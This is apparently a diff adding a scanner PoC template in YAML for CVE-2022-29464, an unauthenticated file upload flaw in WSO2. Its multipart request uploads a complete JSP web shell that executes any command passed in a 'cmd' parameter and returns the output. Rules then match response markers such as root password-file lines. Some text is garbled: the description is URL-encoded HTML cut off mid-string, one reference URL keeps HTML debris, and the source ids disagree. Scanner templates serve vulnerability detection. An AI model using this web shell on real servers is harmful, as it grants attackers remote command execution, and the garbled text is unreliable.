@@ -1,0 +1,138 @@
+Id:
+VulnIde: 'vuln-Tss-6132'
+Name: 'WSO2 fileupload 任意文件上传漏洞 CVE-2022-29464'
+CVEId: 'CVE-2022-29464'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/fileupload/toolsAny'
+    Headers: |-
+      Accept: */*
+      Content-Type: multipart/form-data; boundary=4ef9f369a86bfaadf5ec3177278d49c0
+      User-Agent: python-requests/2.22.0
+    PostData: |-
+      --4ef9f369a86bfaadf5ec3177278d49c0
+      Content-Disposition: form-data; name="1.jsp"; filename="1.jsp"
+      <FORM>
+      <INPUT name='cmd' type=text>
+      <INPUT type=submit value='Run'>
+      </FORM>
+      <%@ page import="java.io.*" %>
+      <%
+      String cmd = request.getParameter("cmd");
+      String output = "";
+      if(cmd != null) {
+      String s = null;
+      try {
+      Process p = Runtime.getRuntime().exec(cmd,null,null);
+      BufferedReader sI = new BufferedReader(new
+      InputStreamReader(p.getInputStream()));
+      while((s = sI.readLine()) != null) { output += s+"</br>"; }
+      }  catch(IOException e) {   e.printStackTrace();   }
+      }
+      %>
+      <pre><%=output %></pre>
+      --4ef9f369a86bfaadf5ec3177278d49c0--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】WSO2 fileupload 任意文件上传漏洞 CVE-2022-29464
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EWSO2 fileupload 任意文件上传漏洞 CVE-2022-29464%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3ECVE-2022-29464 是 Orange Tsai发现的 WSO2 上的严重漏洞。该漏洞是一种未经身份验证的无限制任意文件上传，允许未经身份验证的攻击者通过上传恶意 JSP 文件在 WSO2 服务器上获得 RCE。%3C/p%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EWSO2 API Manager 2.2.0 and above
+  WSO2 Identity Server 5.2.0 and above
+  WSO2 Identity Server Analytics 5.4.0, 5.4.1, 5.5.0, 5.6.0
+  WSO2 Identity Server as Key Manager 5.3.0 and above
+  WSO2 Enterprise Integrator 6.2.0 and above
+  %3C/pre%3E
+  %3Ch2%3E环境搭建%3C/h2%3E
+  %3Cp%3E%3Ca href="https://github.com/wso2/product-apim/releases/download/v4.0.0/wso2am-4.0.0.zip"%3Ehttps://github.com/wso2/product-apim/releases/download/v4.0.0/wso2am-4.0.0.zip%3C/a%3E%3C/p%3E
+  %3Cp%3E%3Ca href="https://github.com/wso2/product-apim/archive/refs/tags/v4.0.0.zip"%3Ehttps://github.com/wso2/product-apim/archive/refs/tags/v4.0.0.zip%3C/a%3E%3C/p%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E下载 releases 后进入 bin目录, 执行 api.manager.sh文件，并开启 debug 方便远程调试%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664668968567.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E打开 product-apim-4.0.0 ，下载依赖，连接Debug进行调试分析%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11634）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111634
+  https://github.com/wso2/product-apim/releases/download/v4.0.0/wso2am-4.0.0.zip
+  https://github.com/wso2/product-apim/releases/download/v4.0.0/wso2am-4.0.0.zip%3C/a%3E%3C/p%3E
+  https://github.com/wso2/product-apim/archive/refs/tags/v4.0.0.zip
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WSO2 fileupload 任意文件上传漏洞 CVE-2022-29464
+    Description: |
+      【语料描述】WSO2 fileupload 任意文件上传漏洞 CVE-2022-29464
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EWSO2 fileupload 任意文件上传漏洞 CVE-2022-29464%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3ECVE-2022-29464 是 Orange Tsai发现的 WSO2 上的严重漏洞。该漏洞是一种未经身份验证的无限制任意文件上传，允许未经身份验证的攻击者通过上传恶意 JSP 文件在 WSO2 服务器上获得 RCE。%3C/p%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EWSO2 API Manager 2.2.0 and above
+      WSO2 Identity Server 5.2.0 and above
+      WSO2 Identity Server Analytics 5.4.0, 5.4.1, 5.5.0, 5.6.0
+      WSO2 Identity Server as Key Manager 5.3.0 and above
+      WSO2 Enterprise Integrator 6.2.0 and above
+      %3C/pre%3E
+      %3Ch2%3E环境搭建%3C/h2%3E
+      %3Cp%3E%3Ca href="https://github.com/wso2/product-apim/releases/download/v4.0.0/wso2am-4.0.0.zip"%3Ehttps://github.com/wso2/product-apim/releases/download/v4.0.0/wso2am-4.0.0.zip%3C/a%3E%3C/p%3E
+      %3Cp%3E%3Ca href="https://github.com/wso2/product-apim/archive/refs/tags/v4.0.0.zip"%3Ehttps://github.com/wso2/product-apim/archive/refs/tags/v4.0.0.zip%3C/a%3E%3C/p%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E下载 releases 后进入 bin目录, 执行 api.manager.sh文件，并开启 debug 方便远程调试%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664668968567.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E打开 product-apim-4.0.0 ，下载依赖，连接Debug进行调试分析%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11634）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11634)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11634). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
